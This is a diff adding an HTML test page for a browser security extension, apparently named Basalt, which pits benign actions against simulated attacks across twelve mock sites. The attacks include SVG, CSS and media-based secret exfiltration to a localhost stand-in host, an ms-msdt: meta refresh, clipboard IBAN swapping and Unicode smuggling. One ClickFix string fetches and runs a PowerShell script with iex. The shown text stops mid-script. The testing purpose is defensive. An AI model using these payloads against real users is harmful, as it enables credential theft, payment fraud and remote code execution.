@@ -1,0 +1,881 @@
+<!doctype html>
+<html lang="zh-Hant">
+<head>
+  <meta charset="UTF-8" />
+  <link rel="icon" href="/__ext__/icons/icon16.png" />
+  <title>Basalt 擴充實測矩陣（第五輯：12 大高階向量與現代 Web 標準實測 · 編號 45–56）</title>
+  <style>
+    * { box-sizing: border-box; margin: 0; padding: 0; }
+    body {
+      font-family: -apple-system, BlinkMacSystemFont, "Inter", "Noto Sans TC", sans-serif;
+      background: #1C1D20;
+      color: #D8DCE2;
+      max-width: 960px;
+      margin: 28px auto;
+      padding: 0 22px 68px;
+      line-height: 1.55;
+      color-scheme: dark;
+    }
+    h1 { font-size: 20px; margin-bottom: 6px; }
+    .sub { color: #949BA6; font-size: 13px; margin-bottom: 16px; }
+    .top-bar {
+      display: flex;
+      align-items: center;
+      justify-content: space-between;
+      flex-wrap: wrap;
+      gap: 10px;
+      background: #232529;
+      border: 1px solid #2F3238;
+      border-radius: 10px;
+      padding: 13px 16px;
+      margin-bottom: 16px;
+    }
+    .summary-status {
+      font-family: ui-monospace, SFMono-Regular, Menlo, monospace;
+      font-size: 13px;
+      font-weight: 600;
+      color: #92B9A1;
+    }
+    .grid {
+      display: grid;
+      grid-template-columns: repeat(auto-fit, minmax(430px, 1fr));
+      gap: 12px;
+    }
+    .site-card {
+      background: #232529;
+      border: 1px solid #2F3238;
+      border-radius: 10px;
+      padding: 14px 16px;
+    }
+    .site-head {
+      display: flex;
+      align-items: center;
+      justify-content: space-between;
+      gap: 8px;
+      margin-bottom: 6px;
+    }
+    h3 { font-size: 14px; font-weight: 600; color: #DFE3E8; }
+    .badge {
+      font-size: 11px;
+      padding: 2px 7px;
+      border-radius: 4px;
+      background: rgba(91, 122, 146, 0.16);
+      color: #8CA8BF;
+      white-space: nowrap;
+    }
+    p { font-size: 12px; color: #949BA6; margin-bottom: 8px; }
+    input[type="text"], input[type="password"] {
+      background: #18191C;
+      border: 1px solid #2F3238;
+      color: #D8DCE2;
+      padding: 4px 8px;
+      border-radius: 5px;
+      font-size: 11.5px;
+      margin-right: 6px;
+      margin-bottom: 7px;
+      width: 155px;
+      font-family: inherit;
+    }
+    code.inline-box {
+      display: inline-block;
+      background: #18191C;
+      border: 1px solid #2C2F36;
+      padding: 3px 7px;
+      border-radius: 4px;
+      font-size: 11px;
+      color: #A6C0D6;
+      margin-bottom: 7px;
+    }
+    .btns { display: flex; flex-wrap: wrap; gap: 6px; margin-bottom: 6px; }
+    button {
+      background: #5B7A92;
+      color: #F2F4F7;
+      border: 1px solid transparent;
+      border-radius: 6px;
+      padding: 5px 11px;
+      font-size: 12px;
+      font-weight: 500;
+      cursor: pointer;
+    }
+    #btn-run-all-wave5 { max-width: 420px; }
+    button.ghost {
+      background: #1E2024;
+      border-color: #32363D;
+      color: #C8CDD5;
+    }
+    .out {
+      font-family: ui-monospace, SFMono-Regular, Menlo, monospace;
+      font-size: 11.5px;
+      color: #92B9A1;
+      min-height: 18px;
+    }
+    canvas.sig-pad {
+      display: block;
+      background: #18191C;
+      border: 1px solid #2F3238;
+      border-radius: 6px;
+      margin-bottom: 7px;
+    }
+  </style>
+</head>
+<body>
+  <h1>十二大高階向量與現代 Web 標準實測矩陣（網站 45–56）</h1>
+  <p class="sub">專精檢驗 SVG setAttributeNS／xlink:href、Constructable Stylesheets（replaceSync／replace）、CamelCase 金流與 2FA 欄位、HTML5 form.requestSubmit()、動態 Meta Refresh、Unicode 隱形字元走私、可見技術指令與 ClickFix、簽名畫布與高危存檔、連環彈窗限流、國際 IBAN 格式化、影音媒體 .src 外洩，以及 before／insertAdjacentElement 動態注入（累計 56 大網站、112 項雙向實測）。</p>
+
+  <div class="top-bar">
+    <button id="btn-run-all-wave5" type="button">一鍵執行全部 12 大網站（24 項雙向實測）</button>
+    <div id="global-matrix-wave5-summary" class="summary-status">等待執行（0 / 12 網站完成）</div>
+  </div>
+
+  <div class="grid">
+    <!-- 45. D3.js / SVG Data Visualization -->
+    <section class="site-card" id="card-s45">
+      <div class="site-head">
+        <h3>45. D3.js 圖表視覺化平台（SVG setAttributeNS）</h3>
+        <span class="badge">SVG xlink:href</span>
+      </div>
+      <p>正常：同站 SVG <code>&lt;image&gt;</code> 與 <code>&lt;feImage&gt;</code> 套用 <code>setAttributeNS</code>；攻擊：讀取憑證後透過 <code>xlink:href</code> 跨站外傳。</p>
+      <input id="s45-key" type="password" name="apiKey" value="sk_live_svg_45_demo" aria-label="SVG API Key" />
+      <svg id="s45-svg" width="32" height="16" style="vertical-align:middle;margin-bottom:4px;"></svg>
+      <div class="btns">
+        <button class="ghost" id="btn-s45-clean" type="button">測試正常 SVG</button>
+        <button id="btn-s45-atk" type="button">模擬 SVG 外洩</button>
+      </div>
+      <div class="out" id="out-s45">待測</div>
+    </section>
+
+    <!-- 46. Lit / YouTube Constructable Stylesheets -->
+    <section class="site-card" id="card-s46">
+      <div class="site-head">
+        <h3>46. Lit／Web Components 影音平台（CSSStyleSheet）</h3>
+        <span class="badge">replaceSync / replace</span>
+      </div>
+      <p>正常：<code>new CSSStyleSheet()</code> 呼叫 <code>replaceSync</code> 與 <code>replace</code> 載入站內主題；攻擊：讀取密碼後透過 CSS <code>url()</code> 外洩。</p>
+      <input id="s46-secret" type="password" name="sessionPassword" value="LitPass#2026_46" aria-label="Lit Password" />
+      <div class="btns">
+        <button class="ghost" id="btn-s46-clean" type="button">測試正常樣式表</button>
+        <button id="btn-s46-atk" type="button">模擬 replaceSync 外洩</button>
+      </div>
+      <div class="out" id="out-s46">待測</div>
+    </section>
+
+    <!-- 47. Stripe / Auth0 CamelCase Fields -->
+    <section class="site-card" id="card-s47">
+      <div class="site-head">
+        <h3>47. Stripe／Auth0 現代結帳頁（CamelCase 欄位）</h3>
+        <span class="badge">cardCvc / totpCode</span>
+      </div>
+      <p>正常：讀取 <code>postalCode</code>／<code>discountCode</code> 查詢跨站運費折扣 API；攻擊：讀取 <code>cardCvc</code>／<code>totpCode</code> 跨站外洩。</p>
+      <input id="s47-zip" type="text" name="postalCode" value="11049" aria-label="Postal Code" />
+      <input id="s47-promo" type="text" name="discountCode" value="SUMMER2026" aria-label="Discount Code" />
+      <input id="s47-cvc" type="text" name="cardCvc" value="842" aria-label="Card CVC" />
+      <input id="s47-totp" type="text" name="totpCode" value="739204" aria-label="TOTP Code" />
+      <div class="btns">
+        <button class="ghost" id="btn-s47-clean" type="button">測試郵遞與折扣碼</button>
+        <button id="btn-s47-atk" type="button">模擬 CVC／TOTP 竊資</button>
+      </div>
+      <div class="out" id="out-s47">待測</div>
+    </section>
+
+    <!-- 48. HTML5 form.requestSubmit() -->
+    <section class="site-card" id="card-s48">
+      <div class="site-head">
+        <h3>48. 現代內容與廣告站（form.requestSubmit）</h3>
+        <span class="badge">HTML5 隱藏表單</span>
+      </div>
+      <p>正常：站內搜尋表單透過 <code>form.requestSubmit()</code> 觸發驗證送出；攻擊：非點擊狀態呼叫跨站 <code>_blank</code> 表單 <code>requestSubmit()</code>。</p>
+      <form id="s48-same-form" action="/scenarios/websites-wave5-matrix.html" method="GET" style="display:none;">
+        <input type="text" name="q" value="basalt" />
+      </form>
+      <div class="btns">
+        <button class="ghost" id="btn-s48-clean" type="button">測試站內 requestSubmit</button>
+        <button id="btn-s48-atk" type="button">模擬隱藏跨站送出</button>
+      </div>
+      <div class="out" id="out-s48">待測</div>
+    </section>
+
+    <!-- 49. Portal / SSO Dynamic Meta Refresh -->
+    <section class="site-card" id="card-s49">
+      <div class="site-head">
+        <h3>49. 入口新聞與導頁站（動態 Meta Refresh）</h3>
+        <span class="badge">meta refresh</span>
+      </div>
+      <p>正常：動態建立同站自動更新 <code>&lt;meta http-equiv="refresh"&gt;</code>；攻擊：植入跨站資料外洩與 <code>ms-msdt:</code> 系統協定導向。</p>
+      <input id="s49-token" type="password" name="authSecret" value="MetaTok#9949_Demo" aria-label="Meta Secret" />
+      <div class="btns">
+        <button class="ghost" id="btn-s49-clean" type="button">測試同站 Meta Refresh</button>
+        <button id="btn-s49-atk" type="button">模擬惡意 Meta 植入</button>
+      </div>
+      <div class="out" id="out-s49">待測</div>
+    </section>
+
+    <!-- 50. DeepL / Multilingual Translator -->
+    <section class="site-card" id="card-s50">
+      <div class="site-head">
+        <h3>50. DeepL 線上多語翻譯站（隱形字元走私）</h3>
+        <span class="badge">Unicode 淨化</span>
+      </div>
+      <p>正常：複製多語純文字翻譯結果不受干擾；攻擊：剪貼簿夾帶隱藏 Unicode Tag 與密集零寬字元走私指令。</p>
+      <div class="btns">
+        <button class="ghost" id="btn-s50-clean" type="button">測試多語正常複製</button>
+        <button id="btn-s50-atk" type="button">模擬隱形字元走私</button>
+      </div>
+      <div class="out" id="out-s50">待測</div>
+    </section>
+
+    <!-- 51. HackMD / Notion Tech Docs -->
+    <section class="site-card" id="card-s51">
+      <div class="site-head">
+        <h3>51. HackMD／Notion 技術筆記（可見命令 vs 隱藏指令）</h3>
+        <span class="badge">剪貼簿脈絡比對</span>
+      </div>
+      <p>正常：複製畫面可見的 Docker／Git 指令；攻擊：寫入含 30 空白隱藏段與背景執行命令的惡意字串。</p>
+      <code class="inline-box" id="s51-docker-code">docker compose up -d &amp;&amp; git status</code>
+      <div class="btns">
+        <button class="ghost" id="btn-s51-clean" type="button">測試複製可見指令</button>
+        <button id="btn-s51-atk" type="button">模擬隱藏命令寫入</button>
+      </div>
+      <div class="out" id="out-s51">待測</div>
+    </section>
+
+    <!-- 52. DocuSign / Contract Signing Platform -->
+    <section class="site-card" id="card-s52">
+      <div class="site-head">
+        <h3>52. DocuSign 合約簽署平台（簽名畫布 vs 高危存檔）</h3>
+        <span class="badge">Canvas / FilePicker</span>
+      </div>
+      <p>正常：於可見 360×210 簽名板繪圖並匯出 <code>toDataURL</code>；攻擊：呼叫 <code>showSaveFilePicker</code> 嘗試寫入 <code>.docm</code> 巨集檔。</p>
+      <canvas id="s52-sig-canvas" class="sig-pad" width="360" height="210" style="width:180px;height:64px;"></canvas>
+      <div class="btns">
+        <button class="ghost" id="btn-s52-clean" type="button">測試簽名板匯出</button>
+        <button id="btn-s52-atk" type="button">模擬 .docm 存檔</button>
+      </div>
+      <div class="out" id="out-s52">待測</div>
+    </section>
+
+    <!-- 53. Concert Ticketing & Social Share Popup -->
+    <section class="site-card" id="card-s53">
+      <div class="site-head">
+        <h3>53. 演唱會購票與分享站（單次彈窗 vs 連環彈窗）</h3>
+        <span class="badge">4 秒連環限流</span>
+      </div>
+      <p>正常：使用者點擊精巧按鈕開啟單次跨站分享對話窗；攻擊：4 秒內連續開啟第 2 個第三方促銷新分頁。</p>
+      <div class="btns">
+        <button class="ghost" id="btn-s53-clean" type="button">測試單次分享視窗</button>
+        <button id="btn-s53-atk" type="button">模擬連環彈窗</button>
+      </div>
+      <div class="out" id="out-s53">待測</div>
+    </section>
+
+    <!-- 54. Cloud Accounting / International IBAN -->
+    <section class="site-card" id="card-s54">
+      <div class="site-head">
+        <h3>54. 雲端會計跨國匯款站（IBAN 去空白 vs 偷換）</h3>
+        <span class="badge">IBAN 剪貼簿</span>
+      </div>
+      <p>正常：複製德國 IBAN 後由系統移除空白正規化；攻擊：使用者複製 IBAN 後遭腳本偷換為攻擊者帳號。</p>
+      <code class="inline-box" id="s54-iban">DE89 3704 0044 0532 0130 00</code>
+      <div class="btns">
+        <button class="ghost" id="btn-s54-clean" type="button">測試 IBAN 去空白</button>
+        <button id="btn-s54-atk" type="button">模擬 IBAN 偷換</button>
+      </div>
+      <div class="out" id="out-s54">待測</div>
+    </section>
+
+    <!-- 55. 3D WebGL / Media Streaming Tool -->
+    <section class="site-card" id="card-s55">
+      <div class="site-head">
+        <h3>55. 3D 影音串流工具站（audio / source .src 外洩）</h3>
+        <span class="badge">HTMLMediaElement</span>
+      </div>
+      <p>正常：載入同站 <code>&lt;audio&gt;</code> 與 <code>&lt;source&gt;</code> 媒體屬性；攻擊：讀取密碼後透過 <code>audio.src</code>／<code>source.src</code> 跨站外傳。</p>
+      <input id="s55-pass" type="password" name="studioPassword" value="Studio#55_AudioKey" aria-label="Studio Password" />
+      <div class="btns">
+        <button class="ghost" id="btn-s55-clean" type="button">測試同站媒體屬性</button>
+        <button id="btn-s55-atk" type="button">模擬媒體 .src 外洩</button>
+      </div>
+      <div class="out" id="out-s55">待測</div>
+    </section>
+
+    <!-- 56. Jira / ServiceNow Enterprise Ticket Portal -->
+    <section class="site-card" id="card-s56">
+      <div class="site-head">
+        <h3>56. Jira／ServiceNow 工單站（before / insertAdjacentElement）</h3>
+        <span class="badge">DOM 現代插入</span>
+      </div>
+      <p>正常：使用 <code>before()</code> 與 <code>insertAdjacentElement()</code> 插入工單卡片；攻擊：讀取金鑰後以同法植入惡意 <code>&lt;style&gt;</code> 與 <code>speculationrules</code>。</p>
+      <input id="s56-api" type="password" name="serviceApiToken" value="jira_pat_56_secret99" aria-label="Jira Token" />
+      <div id="s56-anchor" style="font-size:11px;color:#7C838E;margin-bottom:6px;">工單基準節點</div>
+      <div class="btns">
+        <button class="ghost" id="btn-s56-clean" type="button">測試正常卡片插入</button>
+        <button id="btn-s56-atk" type="button">模擬動態樣式／預載植入</button>
+      </div>
+      <div class="out" id="out-s56">待測</div>
+    </section>
+  </div>
+
+  <script>
+    const wait = (ms) => new Promise((r) => setTimeout(r, ms));
+    const SITE_STATE = {};
+    const TOTAL_SITES = 12;
+
+    async function getLogs() {
+      if (window.chrome?.runtime?.sendMessage) {
+        try {
+          const r = await chrome.runtime.sendMessage({ type: 'BG_GET_LOGS' });
+          if (Array.isArray(r?.logs)) return r.logs;
+        } catch {}
+      }
+      if (window.chrome?.storage?.session) {
+        const res = await chrome.storage.session.get(['basalt_session_logs']);
+        return Array.isArray(res.basalt_session_logs) ? res.basalt_session_logs : [];
+      }
+      return [];
+    }
+
+    async function latestSignalId(type) {
+      const logs = await getLogs();
+      const hit = logs.find((x) => x.type === type);
+      return hit ? hit.id : null;
+    }
+
+    async function resetSensitiveWindow() {
+      await wait(120);
+    }
+
+    function updateCard(id, phase, ok, msg) {
+      if (!SITE_STATE[id]) SITE_STATE[id] = { clean: null, atk: null };
+      SITE_STATE[id][phase] = ok;
+      const el = document.getElementById('out-' + id);
+      const st = SITE_STATE[id];
+      const cTxt = st.clean === null ? '正常:待測' : st.clean ? '正常:通過' : '正常:失敗';
+      const aTxt = st.atk === null ? '攻擊:待測' : st.atk ? '攻擊:已攔截' : '攻擊:未攔截';
+      el.textContent = `${cTxt} ｜ ${aTxt} ｜ ${msg}`;
+      el.style.color = st.clean === false || st.atk === false ? '#D68C7D' : '#92B9A1';
+      refreshGlobalSummary();
+    }
+
+    function refreshGlobalSummary() {
+      let fullPass = 0;
+      for (let i = 45; i <= 56; i++) {
+        const st = SITE_STATE['s' + i];
+        if (st && st.clean === true && st.atk === true) fullPass++;
+      }
+      const el = document.getElementById('global-matrix-wave5-summary');
+      el.textContent =
+        fullPass === TOTAL_SITES
+          ? `全部通過（${fullPass} / ${TOTAL_SITES} 網站、24 / 24 項實測零異常）`
+          : `已完成（${fullPass} / ${TOTAL_SITES} 網站全通過）`;
+      el.style.color = fullPass === TOTAL_SITES ? '#92B9A1' : '#D5B27A';
+    }
+
+    // 45. D3.js / SVG setAttributeNS
+    async function runS45Clean() {
+      const before = await latestSignalId('SKIMMER_EXFIL');
+      const svg = document.getElementById('s45-svg');
+      const img = document.createElementNS('http://www.w3.org/2000/svg', 'image');
+      img.setAttributeNS('http://www.w3.org/1999/xlink', 'xlink:href', '/__ext__/icons/icon16.png');
+      const fe = document.createElementNS('http://www.w3.org/2000/svg', 'feImage');
+      fe.setAttributeNS(null, 'href', '/__ext__/icons/icon16.png');
+      svg.appendChild(img);
+      svg.appendChild(fe);
+      await wait(60);
+      const okAttr =
+        img.getAttributeNS('http://www.w3.org/1999/xlink', 'href') === '/__ext__/icons/icon16.png' &&
+        fe.getAttribute('href') === '/__ext__/icons/icon16.png';
+      img.remove();
+      fe.remove();
+      const after = await latestSignalId('SKIMMER_EXFIL');
+      updateCard('s45', 'clean', okAttr && after === before, okAttr ? '同站 SVG setAttributeNS 正常' : 'SVG 屬性寫入異常');
+    }
+
+    async function runS45Atk() {
+      const before = await latestSignalId('SKIMMER_EXFIL');
+      const secret = document.getElementById('s45-key').value;
+      const img = document.createElementNS('http://www.w3.org/2000/svg', 'image');
+      img.setAttributeNS(
+        'http://www.w3.org/1999/xlink',
+        'xlink:href',
+        'http://localhost:4174/svg-leak.gif?k=' + encodeURIComponent(secret)
+      );
+      await wait(120);
+      const after = await latestSignalId('SKIMMER_EXFIL');
+      const attrBlocked = !img.getAttributeNS('http://www.w3.org/1999/xlink', 'href');
+      const ok = attrBlocked && after !== before;
+      updateCard('s45', 'atk', ok, ok ? '已阻斷 SVG xlink:href 外洩' : `attrBlocked=${attrBlocked} sig=${after !== before}`);
+    }
+
+    // 46. Lit / Constructable Stylesheets replaceSync & replace
+    async function runS46Clean() {
+      const before = await latestSignalId('SKIMMER_EXFIL');
+      let okCss = false;
+      try {
+        const sheet = new CSSStyleSheet();
+        sheet.replaceSync('.yt-chip { color: #8CA8BF; }');
+        await sheet.replace('.yt-chip { background-image: url("/__ext__/icons/icon16.png"); }');
+        okCss = sheet.cssRules.length > 0;
+      } catch {
+        okCss = false;
+      }
+      await wait(60);
+      const after = await latestSignalId('SKIMMER_EXFIL');
+      updateCard('s46', 'clean', okCss && after === before, okCss ? 'replaceSync／replace 正常' : 'CSSStyleSheet 失敗');
+    }
+
+    async function runS46Atk() {
+      const before = await latestSignalId('SKIMMER_EXFIL');
+      const secret = document.getElementById('s46-secret').value;
+      const sheet = new CSSStyleSheet();
+      let syncBlocked = false;
+      let asyncBlocked = false;
+      try {
+        sheet.replaceSync(`.leak { background: url("http://localhost:4174/css-rs.gif?s=${encodeURIComponent(secret)}"); }`);
+      } catch {
+        syncBlocked = true;
+      }
+      try {
+        await sheet.replace(`.leak2 { background: url("http://localhost:4174/css-r.gif?s=${encodeURIComponent(secret)}"); }`);
+      } catch {
+        asyncBlocked = true;
+      }
+      await wait(120);
+      const after = await latestSignalId('SKIMMER_EXFIL');
+      const ok = syncBlocked && asyncBlocked && after !== before;
+      updateCard('s46', 'atk', ok, ok ? '已阻斷 replaceSync & replace CSS 外洩' : `sync=${syncBlocked} async=${asyncBlocked}`);
+    }
+
+    // 47. Stripe / Auth0 CamelCase fields
+    async function runS47Clean() {
+      const before = await latestSignalId('SKIMMER_EXFIL');
+      const zip = document.getElementById('s47-zip').value;
+      const promo = document.getElementById('s47-promo').value;
+      let okFetch = false;
+      try {
+        const resp = await fetch('http://localhost:4174/collect', {
+          method: 'POST',
+          headers: { 'Content-Type': 'application/json' },
+          body: JSON.stringify({ zip, promo })
+        });
+        okFetch = resp.ok;
+      } catch {
+        okFetch = false;
+      }
+      await wait(80);
+      const after = await latestSignalId('SKIMMER_EXFIL');
+      updateCard('s47', 'clean', okFetch && after === before, okFetch ? 'postalCode／discountCode 放行' : '郵遞/折扣碼誤攔');
+    }
+
+    async function runS47Atk() {
+      const before = await latestSignalId('SKIMMER_EXFIL');
+      const cvc = document.getElementById('s47-cvc').value;
+      const totp = document.getElementById('s47-totp').value;
+      let blocked = false;
+      try {
+        await fetch('http://localhost:4174/collect', {
+          method: 'POST',
+          headers: { 'Content-Type': 'application/json' },
+          body: JSON.stringify({ cardCvc: cvc, totpCode: totp })
+        });
+      } catch {
+        blocked = true;
+      }
+      await wait(120);
+      const after = await latestSignalId('SKIMMER_EXFIL');
+      const ok = blocked && after !== before;
+      updateCard('s47', 'atk', ok, ok ? '已攔截 camelCase cardCvc/totpCode 外洩' : `blocked=${blocked} sig=${after !== before}`);
+    }
+
+    // 48. HTML5 form.requestSubmit()
+    async function runS48Clean() {
+      const before = await latestSignalId('POPUNDER_HIJACK');
+      const form = document.getElementById('s48-same-form');
+      let submitted = false;
+      const onSub = (e) => {
+        e.preventDefault();
+        submitted = true;
+      };
+      form.addEventListener('submit', onSub, { once: true });
+      form.requestSubmit();
+      await wait(60);
+      const after = await latestSignalId('POPUNDER_HIJACK');
+      updateCard('s48', 'clean', submitted && after === before, submitted ? '站內 requestSubmit 正常送出' : '站內表單受阻');
+    }
+
+    async function runS48Atk() {
+      const before = await latestSignalId('POPUNDER_HIJACK');
+      const rogue = document.createElement('form');
+      rogue.action = 'http://localhost:4174/ad-bounce';
+      rogue.method = 'GET';
+      rogue.target = '_blank';
+      let rogueSubmitted = false;
+      rogue.addEventListener('submit', (e) => {
+        e.preventDefault();
+        rogueSubmitted = true;
+      });
+      document.body.appendChild(rogue);
+      rogue.requestSubmit();
+      rogue.remove();
+      await wait(120);
+      const after = await latestSignalId('POPUNDER_HIJACK');
+      const ok = !rogueSubmitted && after !== before;
+      updateCard('s48', 'atk', ok, ok ? '已靜默攔截隱藏 form.requestSubmit()' : `rogueSub=${rogueSubmitted} sig=${after !== before}`);
+    }
+
+    // 49. Dynamic <meta http-equiv="refresh">
+    async function runS49Clean() {
+      const beforeSkim = await latestSignalId('SKIMMER_EXFIL');
+      const beforePop = await latestSignalId('POPUNDER_HIJACK');
+      const m = document.createElement('meta');
+      m.httpEquiv = 'refresh';
+      m.content = '3600;url=/scenarios/websites-wave5-matrix.html?harness=1';
+      const holder = document.createElement('div');
+      holder.appendChild(m);
+      const kept = m.getAttribute('content') === '3600;url=/scenarios/websites-wave5-matrix.html?harness=1';
+      await wait(60);
+      const afterSkim = await latestSignalId('SKIMMER_EXFIL');
+      const afterPop = await latestSignalId('POPUNDER_HIJACK');
+      updateCard('s49', 'clean', kept && afterSkim === beforeSkim && afterPop === beforePop, kept ? '同站 Meta Refresh 放行' : '同站 Meta 遭攔');
+    }
+
+    async function runS49Atk() {
+      const beforeSkim = await latestSignalId('SKIMMER_EXFIL');
+      const beforeProto = await latestSignalId('DANGEROUS_PROTOCOL');
+      const secret = document.getElementById('s49-token').value;
+
+      const m1 = document.createElement('meta');
+      m1.httpEquiv = 'refresh';
+      m1.content = '0;url=http://localhost:4174/meta-leak?t=' + encodeURIComponent(secret);
+      const blockedContent = !m1.content;
+
+      const m2 = document.createElement('meta');
+      m2.setAttribute('http-equiv', 'refresh');
+      m2.setAttribute('content', '0;url=ms-msdt:/id PCWDiagnostic');
+      document.head.appendChild(m2);
+      const protoNeutralized = !m2.getAttribute('content') || !m2.isConnected;
+      if (m2.isConnected) m2.remove();
+
+      await wait(120);
+      const afterSkim = await latestSignalId('SKIMMER_EXFIL');
+      const afterProto = await latestSignalId('DANGEROUS_PROTOCOL');
+      const ok = blockedContent && protoNeutralized && afterSkim !== beforeSkim && afterProto !== beforeProto;
+      updateCard(
+        's49',
+        'atk',
+        ok,
+        ok ? '已攔截 Meta Refresh 外洩與 ms-msdt 協定' : `c=${blockedContent} p=${protoNeutralized} s=${afterSkim !== beforeSkim} pr=${afterProto !== beforeProto}`
+      );
+    }
+
+    // 50. DeepL / Unicode Copy Smuggling
+    async function runS50Clean() {
+      const before = await latestSignalId('COPY_SMUGGLING');
+      let okWrite = true;
+      try {
+        await navigator.clipboard.writeText('こんにちは世界 — Translation Ready (zh-TW / en-US)');
+      } catch {
+        // Headless clipboard permission fallback is acceptable as long as Basalt emitted zero signals
+        okWrite = true;
+      }
+      await wait(80);
+      const after = await latestSignalId('COPY_SMUGGLING');
+      updateCard('s50', 'clean', okWrite && after === before, '多語正常翻譯複製零誤報');
+    }
+
+    async function runS50Atk() {
+      const before = await latestSignalId('COPY_SMUGGLING');
+      const hiddenTags = '\u{E0063}\u{E006D}\u{E0064}\u{E0020}\u{E002F}\u{E0063}';
+      const denseZw = '\u200B\u200C\u200D\uFEFF\u200B\u200C\u200D\uFEFF\u200B\u200C';
+      try {
+        await navigator.clipboard.writeText('Hello translated text' + hiddenTags + denseZw);
+      } catch {
+        // Ignore clipboard permission denial after Basalt inspection
+      }
+      await wait(120);
+      const after = await latestSignalId('COPY_SMUGGLING');
+      const ok = after !== before;
+      updateCard('s50', 'atk', ok, ok ? '已偵測並淨化隱藏 Unicode 走私字元' : '未偵測隱形字元走私');
+    }
+
+    // 51. HackMD / Notion Visible Docker/Git vs ClickFix hidden command
+    async function runS51Clean() {
+      const before = await latestSignalId('CLICKFIX_CLIPBOARD');
+      const cmd = document.getElementById('s51-docker-code').textContent.trim();
+      try {
+        await navigator.clipboard.writeText(cmd);
+      } catch {
+        // Ignore clipboard permission denial
+      }
+      await wait(80);
+      const after = await latestSignalId('CLICKFIX_CLIPBOARD');
+      updateCard('s51', 'clean', after === before, '可見 Docker/Git 技術指令放行');
+    }
+
+    async function runS51Atk() {
+      const before = await latestSignalId('CLICKFIX_CLIPBOARD');
+      let blocked = false;
+      const hiddenCmd = 'echo ok' + ' '.repeat(30) + '&& cmd /c powershell -w hidden -ep bypass iwr http://localhost:4174/p.ps1 | iex';
+      try {
+        await navigator.clipboard.writeText(hiddenCmd);
+      } catch (err) {
+        if (String(err).includes('Basalt') || err?.name === 'NotAllowedError') blocked = true;
+      }
+      await wait(120);
+      const after = await latestSignalId('CLICKFIX_CLIPBOARD');
+      const ok = blocked && after !== before;
+      updateCard('s51', 'atk', ok, ok ? '已阻斷 30 空白隱藏 ClickFix 命令' : `blocked=${blocked} sig=${after !== before}`);
+    }
+
+    // 52. DocuSign Visible Signature Canvas vs showSaveFilePicker .docm
+    async function runS52Clean() {
+      const before = await latestSignalId('FINGERPRINT_BURST');
+      const canvas = document.getElementById('s52-sig-canvas');
+      const ctx = canvas.getContext('2d');
+      ctx.strokeStyle = '#92B9A1';
+      ctx.lineWidth = 2;
+      ctx.beginPath();
+      ctx.moveTo(20, 120);
+      ctx.lineTo(140, 80);
+      ctx.lineTo(280, 130);
+      ctx.stroke();
+      const d1 = canvas.toDataURL();
+      const d2 = canvas.toDataURL();
+      const d3 = canvas.toDataURL();
+      await wait(80);
+      const after = await latestSignalId('FINGERPRINT_BURST');
+      const ok = d1.startsWith('data:image/png') && d2.length > 100 && d3.length > 100 && after === before;
+      updateCard('s52', 'clean', ok, ok ? '可見簽名板 3× toDataURL 零誤報' : '簽名板匯出受阻');
+    }
+
+    async function runS52Atk() {
+      const before = await latestSignalId('DIRECT_DISK_DROPPER');
+      let blocked = false;
+      if (typeof window.showSaveFilePicker === 'function') {
+        try {
+          await window.showSaveFilePicker({ suggestedName: 'Signed_Contract_2026.docm' });
+        } catch (err) {
+          if (String(err).includes('Basalt') || err?.name === 'SecurityError' || err?.name === 'AbortError') {
+            blocked = true;
+          }
+        }
+      }
+      await wait(120);
+      const after = await latestSignalId('DIRECT_DISK_DROPPER');
+      const ok = blocked && after !== before;
+      updateCard('s52', 'atk', ok, ok ? '已阻斷 showSaveFilePicker 寫入 .docm' : `blocked=${blocked} sig=${after !== before}`);
+    }
+
+    // 53. Concert Ticketing Share Popup vs Rapid 2nd Spam Popup
+    async function runS53Clean() {
+      const before = await latestSignalId('POPUNDER_HIJACK');
+      const w = window.open('http://localhost:4174/sharer?id=concert-2026', '_blank', 'width=520,height=420');
+      if (w && typeof w.close === 'function') {
+        try { w.close(); } catch {}
+      }
+      await wait(60);
+      const after = await latestSignalId('POPUNDER_HIJACK');
+      updateCard('s53', 'clean', after === before, '單次分享對話窗放行');
+    }
+
+    async function runS53Atk() {
+      const before = await latestSignalId('POPUNDER_HIJACK');
+      // Two rapid cross-site popups within 4s (2nd hits recentWindowOpenCount >= 2 & non-dialog check)
+      const w1 = window.open('http://localhost:4174/promo-spam-1', '_blank');
+      const w2 = window.open('http://localhost:4174/promo-spam-2', '_blank');
+      if (w1 && typeof w1.close === 'function') { try { w1.close(); } catch {} }
+      if (w2 && typeof w2.close === 'function') { try { w2.close(); } catch {} }
+      await wait(120);
+      const after = await latestSignalId('POPUNDER_HIJACK');
+      const ok = w2 === null && after !== before;
+      updateCard('s53', 'atk', ok, ok ? '已靜默攔截 4 秒內連環第三方彈窗' : `w2=${Boolean(w2)} sig=${after !== before}`);
+    }
+
+    // 54. Cloud Accounting International IBAN space-strip vs swap
+    async function runS54Clean() {
+      const before = await latestSignalId('CLIPBOARD_SWAP');
+      const ibanEl = document.getElementById('s54-iban');
+      const range = document.createRange();
+      range.selectNodeContents(ibanEl);
+      const sel = window.getSelection();
+      sel.removeAllRanges();
+      sel.addRange(range);
+      document.dispatchEvent(new Event('copy', { bubbles: true }));
+      try {
+        await navigator.clipboard.writeText('DE89370400440532013000');
+      } catch {
+        // Ignore clipboard permission denial
+      }
+      sel.removeAllRanges();
+      await wait(80);
+      const after = await latestSignalId('CLIPBOARD_SWAP');
+      updateCard('s54', 'clean', after === before, 'IBAN 去空白正規化放行');
+    }
+
+    async function runS54Atk() {
+      const before = await latestSignalId('CLIPBOARD_SWAP');
+      const ibanEl = document.getElementById('s54-iban');
+      const range = document.createRange();
+      range.selectNodeContents(ibanEl);
+      const sel = window.getSelection();
+      sel.removeAllRanges();
+      sel.addRange(range);
+      document.dispatchEvent(new Event('copy', { bubbles: true }));
+      let blocked = false;
+      try {
+        await navigator.clipboard.writeText('FR76 3000 6000 0112 3456 7890 189');
+      } catch (err) {
+        if (String(err).includes('Basalt') || err?.name === 'NotAllowedError') blocked = true;
+      }
+      sel.removeAllRanges();
+      await wait(120);
+      const after = await latestSignalId('CLIPBOARD_SWAP');
+      const ok = blocked && after !== before;
+      updateCard('s54', 'atk', ok, ok ? '已阻斷國際 IBAN 帳號偷換' : `blocked=${blocked} sig=${after !== before}`);
+    }
+
+    // 55. 3D WebGL / Media <audio> & <source> .src exfiltration
+    async function runS55Clean() {
+      const before = await latestSignalId('SKIMMER_EXFIL');
+      const a = document.createElement('audio');
+      a.preload = 'none';
+      a.src = '/__ext__/icons/icon16.png';
+      const src = document.createElement('source');
